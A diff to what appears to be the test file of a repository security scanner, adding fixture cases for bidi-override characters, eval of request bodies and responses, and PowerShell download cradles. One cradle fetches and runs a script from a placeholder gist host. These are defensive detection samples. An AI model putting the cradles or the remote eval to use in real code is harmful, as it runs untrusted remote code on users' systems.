@@ -121,6 +121,39 @@ HOSTILE: dict[str, tuple[dict[str, str | bytes], set[tuple[str, str, str]]]] = {
         {"src/auth.js": f"if (role !== 'admin{BIDI}') {{ deny() }}\n"},
         {(C, "content-bidi", "src/auth.js")},
     ),
+    "bidi closed on the same line in a test string": (
+        {"test/sanitize.test.ts": f"const input = 'a{BIDI}evil{chr(0x202C)}b';\n"},
+        {(W, "content-bidi", "test/sanitize.test.ts")},
+    ),
+    "bidi isolate closed but override left open": (
+        {"src/auth.js": f"x = '{chr(0x2066)}a{chr(0x2069)}' // {BIDI} admin\n"},
+        {(C, "content-bidi", "src/auth.js")},
+    ),
+    "eval of a request body": (
+        {"dev/server.js": "app.post('/run', (req, res) => new Function(req.body.code)());\n"},
+        {(W, "content-remote-eval", "dev/server.js")},
+    ),
+    "eval of a request body and of a response": (
+        {
+            "dev/server.js": "app.post('/run', (req) => eval(req.body.code));\n"
+            "fetch(u).then((r) => r.json()).then((response) => eval(response.data));\n"
+        },
+        {(C, "content-remote-eval", "dev/server.js")},
+    ),
+    "the official Chocolatey installer": (
+        {
+            "scripts/bootstrap.ps1": "iex ((New-Object Net.WebClient).DownloadString("
+            "'https://community.chocolatey.org/install.ps1'))\n"
+        },
+        {(W, "content-powershell-cradle", "scripts/bootstrap.ps1")},
+    ),
+    "a download cradle for another URL": (
+        {
+            "scripts/bootstrap.ps1": "iex ((New-Object Net.WebClient).DownloadString("
+            "'https://gist.example.com/raw/setup.ps1'))\n"
+        },
+        {(C, "content-powershell-cradle", "scripts/bootstrap.ps1")},
+    ),
     "powershell encoded command": (
         {"run.bat": "powershell -NoProfile -enc " + "A" * 40 + "\n"},
         {(C, "content-powershell-cradle", "run.bat")},
@@ -236,6 +269,9 @@ HARMLESS: dict[str, dict[str, str]] = {
     },
     "decode and eval far apart": {
         "scripts/tests.js": "const zip = atob(fixture);\n" + "\n" * 40 + "new Function(code)\n",
+    },
+    "eval of document.body in an XSS test string": {
+        "test/redirect.js": "const url = \"javascript:eval(document.body.innerHTML='x')\";\n",
     },
     "regex exec and cursor execute": {
         "app/db.py": "import base64\nm = PATTERN.exec(s)\n"
